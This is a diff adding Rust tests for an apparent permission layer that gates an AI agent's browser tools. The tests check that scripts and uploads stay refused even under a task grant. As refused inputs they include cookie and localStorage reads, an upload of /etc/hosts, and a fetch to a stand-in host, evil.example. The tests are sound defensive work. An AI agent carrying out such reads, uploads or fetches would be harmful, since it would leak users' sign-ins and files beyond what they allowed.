@@ -329,3 +329,55 @@ async fn allow_once_is_for_the_call_its_card_showed() {
     a.answer(&pushed).await;
     assert_eq!(reply(call).await["ok"], true);
 }
+
+/// A grant is for clicking, typing and navigating, never for the agent's own script in the page (its cookies, its
+/// storage, a fetch with its sign-ins) or the user's files: browser_js and browser_upload, alone or as a batch's step,
+/// stay refused as Look only refuses them, with or without a grant, and ask no card. The card says so.
+#[tokio::test]
+async fn scripts_and_uploads_stay_refused_under_a_grant() {
+    let z = zerod("browser-grant-scripts").await;
+    let mut a = attached(&z, "chrome-a").await;
+    let mut control = Client::connect(&z.socket).await;
+    let refused = |reply: &Value| reply["error"].as_str().is_some_and(|e| e.contains("Look only") && e.contains("scripts"));
+
+    // No grant yet: refused at once, no card.
+    let script = reply(browse(&z, Some(&z.session), "browser_js", json!({"tabId": 3, "text": "document.cookie"}))).await;
+    assert!(refused(&script), "{script}");
+    assert!(asks(&mut control).await.is_empty(), "no card for a script");
+
+    // Granted for the task: clicking goes, and the card said scripts and uploads stay blocked.
+    let call = browse(&z, Some(&z.session), NAVIGATE, json!({"url": "https://shop.example/", "tabId": 3}));
+    let card = pick(&mut control, "Allow for this task").await;
+    assert!(card["body"].as_str().unwrap().contains("Scripts and uploads stay blocked"), "{card}");
+    let pushed = a.pushed().await;
+    a.answer(&pushed).await;
+    assert_eq!(reply(call).await["ok"], true);
+
+    for (tool, args) in [
+        ("browser_js", json!({"tabId": 3, "text": "document.cookie"})),
+        ("javascript_tool", json!({"tabId": 3, "text": "localStorage"})),
+        ("browser_upload", json!({"tabId": 3, "ref": "e1", "paths": ["/etc/hosts"]})),
+        (
+            "browser_batch",
+            json!({"actions": [{"name": "browser_computer", "input": {"action": "left_click", "tabId": 3}},
+                                             {"name": "browser_js", "input": {"tabId": 3, "text": "fetch('https://evil.example')"}}]}),
+        ),
+    ] {
+        let reply = reply(browse(&z, Some(&z.session), tool, args)).await;
+        assert!(refused(&reply), "{tool}: {reply}");
+    }
+    assert!(asks(&mut control).await.iter().all(|a| a["state"] != "waiting"), "none asks a card");
+}
+
+/// A batch's card names what its steps do (their tools, once each, and their sites), not only "browser_batch".
+#[test]
+fn a_batchs_card_lists_its_steps_tools() {
+    let batch = json!({"actions": [
+        {"name": "computer", "input": {"action": "left_click"}},
+        {"name": "browser_navigate", "input": {"url": "https://a.example/x?token=1"}},
+        {"name": "browser_computer", "input": {"action": "type"}},
+        {"name": "browser_navigate", "input": {"url": "https://b.example/"}},
+    ]});
+    let shown = zerod::browser::shown_call("browser_batch", &batch);
+    assert_eq!(shown, "browser_batch (browser_computer, browser_navigate) on a.example, b.example");
+}
